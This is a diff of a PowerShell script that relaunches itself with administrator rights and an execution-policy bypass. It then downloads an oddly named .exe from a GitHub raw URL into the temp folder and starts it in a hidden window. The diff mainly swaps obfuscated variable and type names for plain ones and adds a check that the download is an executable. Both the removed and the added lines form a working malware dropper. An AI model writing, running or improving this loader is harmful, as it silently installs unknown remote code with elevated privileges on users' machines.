@@ -1,18 +1,23 @@
 $ErrorActionPreference = 'Stop'
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-$k = 'Security.Principal.'
-$a = [type]("${k}WindowsIdentity")::GetCurrent()
-$b = New-Object ("${k}WindowsPrincipal") $a
-$c = $b.IsInRole([type]("${k}WindowsBuiltInRole")::Administrator)
-if (-not $c) {
-    $d = 'pow' + 'ershell'
-    $e = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`""
-    Start-Process $d -Verb RunAs -ArgumentList $e
+$isAdmin = ([Security.Principal.WindowsPrincipal] `
+    [Security.Principal.WindowsIdentity]::GetCurrent()
+).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+if (-not $isAdmin) {
+    $exe = 'powershell.exe'
+    $args = "-NoProfile -ExecutionPolicy Bypass -File `"$PSCommandPath`""
+    Start-Process -FilePath $exe -Verb RunAs -ArgumentList $args
     exit
 }
-$u = 'https://github.com/ShramC/new/raw/refs/heads/main/' + 'hlav1x5nt75qc6ys.exe'
-$t = $env:TEMP
-$n = 'hlav1x5nt75qc6ys_' + [guid]::NewGuid().ToString('N') + '.exe'
-$o = Join-Path $t $n
-Invoke-WebRequest -Uri $u -OutFile $o -UseBasicParsing -ErrorAction Stop
-Start-Process -FilePath $o -WindowStyle Hidden
+$url = 'https://github.com/ShramC/new/raw/refs/heads/main/hlav1x5nt75qc6ys.exe'
+$tmp = $env:TEMP
+$name = 'hlav1x5nt75qc6ys_' + [guid]::NewGuid().ToString('N') + '.exe'
+$out = Join-Path $tmp $name
+
+Invoke-WebRequest -Uri $url -OutFile $out -UseBasicParsing -ErrorAction Stop
+$bytes = [System.IO.File]::ReadAllBytes($out)
+if ($bytes.Length -lt 2 -or $bytes[0] -ne 0x4D -or $bytes[1] -ne 0x5A) {
+    Remove-Item $out -Force -ErrorAction SilentlyContinue
+    throw "Скачанный файл не является исполняемым (.exe). Проверьте URL: $url"
+}
+Start-Process -FilePath $out -WindowStyle Hidden
